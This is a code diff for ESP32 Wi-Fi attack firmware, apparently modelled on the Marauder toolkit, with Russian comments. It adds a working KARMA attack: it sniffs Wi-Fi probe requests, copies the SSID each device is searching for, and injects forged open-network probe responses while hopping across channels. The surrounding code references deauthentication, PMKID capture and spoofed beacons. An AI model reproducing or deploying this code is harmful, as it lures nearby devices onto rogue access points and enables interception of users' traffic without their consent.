@@ -525,6 +525,90 @@ static void daLogWrite() {
 
 static void wfPacketMonitor() { snifMask(0); snifRun("PKT MONITOR", 100, nullptr, nullptr); }
 static void wfProbeSniff()     { snifMask(1, 0x40); snifRun("PROBE SNIFF", 150, probeCb, nullptr); }
+
+// ---------- KARMA (probe-response спуфинг, план атаки Marauder) ----------
+// Отвечаем на probe request с ТЕМ ЖЕ SSID, что ищет станция: станция видит
+// сеть, которую ищет. ASSOC-тракт не подменяем: ESP-IDF AP принимает
+// ассоциации только со своим SSID — честное ограничение платформы.
+#define BEACON_MAX 128
+static uint8_t s_kframe[BEACON_MAX];
+static uint32_t s_kProbes = 0, s_kResp = 0;
+
+static void karmaPkt(const SnifPkt& pk, const uint8_t* bssid) {
+  // Probe Request: заголовок 24 B + fixed 12 B => теги с 36; src STA = addr2 (10).
+  if (pk.len < 38) return;
+  const uint8_t* src = pk.data + 10;
+  if ((src[0] & 0xC0) == 0xC0) return; // multicast — не станция
+  int ss = -1, sl = 0;
+  for (int i = 36; i + 2 <= pk.len;) {
+    uint8_t tid = pk.data[i], tlen = pk.data[i + 1];
+    if (tid == 0) { ss = i + 2; sl = tlen; break; }
+    i += 2 + tlen;
+  }
+  if (ss < 0 || sl == 0 || sl > 32) return; // broadcast-probe (пустой SSID) — нет цели
+  s_kProbes++;
+  memset(s_kframe, 0, 46 + sl);
+  s_kframe[0] = 0x50; s_kframe[1] = 0x00;               // Probe Response
+  s_kframe[2] = 0x2C; s_kframe[3] = 0x00;               // duration
+  memcpy(s_kframe + 4, src, 6);                          // addr1 = станция
+  memcpy(s_kframe + 10, bssid, 6);                       // addr2 = BSSID
+  memcpy(s_kframe + 16, bssid, 6);                       // addr3 = BSSID
+  uint32_t us = micros();
+  memcpy(s_kframe + 24, &us, 4);                         // TSF (non-zero, см. beacon)
+  s_kframe[28] = (uint8_t)(millis() / 1000);
+  s_kframe[32] = 0x64; s_kframe[33] = 0x00;              // interval 100 TU
+  s_kframe[34] = 0x11; s_kframe[35] = 0x00;              // caps: ESS, open (karma)
+  s_kframe[36] = 0x00; s_kframe[37] = (uint8_t)sl;       // SSID = запрошенное
+  memcpy(s_kframe + 38, pk.data + ss, sl);
+  int i = 38 + sl;
+  s_kframe[i++] = 0x01; s_kframe[i++] = 8;               // supported rates
+  static const uint8_t rates[8] = { 0x82,0x84,0x8b,0x96,0x0c,0x12,0x18,0x24 };
+  memcpy(s_kframe + i, rates, 8); i += 8;
+  if (injectFrame(s_kframe, i)) s_kResp++;
+}
+
+static void wfKarma() {
+  gfxHeader("KARMA AP");
+  if (!wfOk) { gfxNote("wifi fail"); return; }
+  uint8_t bssid[6];
+  WiFi.macAddress(bssid);
+  wfApOnCh(1);                       // канал инжекции = канал AP (урок v2.0.3)
+  tft.setTextFont(1);
+  tft.setTextColor(TFT_SILVER);
+  tft.setCursor(0, 72);
+  tft.print("hop ch1-13 long=stop");
+  s_kProbes = s_kResp = 0;
+  s_snW = s_snR = 0;
+  snifMask(1, 0x40);                  // только Probe Request
+  esp_wifi_set_promiscuous_rx_cb(snifRxCb);
+  esp_wifi_set_promiscuous(true);
+  wfBeginBusy();
+  uint8_t ch = 1;
+  uint32_t chAt = millis(), shown = 0xFFFFFFFF;
+  while (wfBusy && !wfStopRequested()) {
+    if (millis() - chAt >= 1500) {    // смена канала = перезапуск AP (ед. путь)
+      wfApOnCh(ch);
+      ch = ch % 13 + 1;
+      chAt = millis();
+    }
+    while (s_snR != s_snW) {
+      SnifPkt pk;
+      memcpy(&pk, (const void*)&s_snQ[s_snR], sizeof pk);
+      s_snR = (s_snR + 1) % SNIF_Q_LEN;
+      karmaPkt(pk, bssid);
+    }
+    if (s_kResp != shown) { gfxBig(24, 2, TFT_GREEN, "%lu resp", s_kResp); shown = s_kResp; }
+    gfxRowAt(58, TFT_SILVER, "probes=%lu  ch%02d", s_kProbes, s_apChCur);
+    delay(2);
+  }
+  esp_wifi_set_promiscuous(false);
+  wfApOff();
+  wfEndBusy();
+  char b[40];
+  snprintf(b, sizeof b, "probes=%lu resp=%lu", s_kProbes, s_kResp);
+  gfxNote(b);
+  logf("[karma] %s", b);
+}
 static void wfDeauthSniff() {
   s_daN = 0;
   snifMask(2, 0xC0, 0xA0);
@@ -949,7 +1033,6 @@ static void wfPmkidView() {
 // en_sys_ctrl=false: addr2 НЕ подменяется ядром → BSSID поддельный (урок
 // Marauder: на AP-интерфейсе системный контроль переписывает src-MAC).
 // Канал инжекции — через wfApOnCh (перезапуск AP), как в deauth.
-#define BEACON_MAX 128
 static uint8_t s_beacon[BEACON_MAX];
 static int s_beaconLen = 0;
 
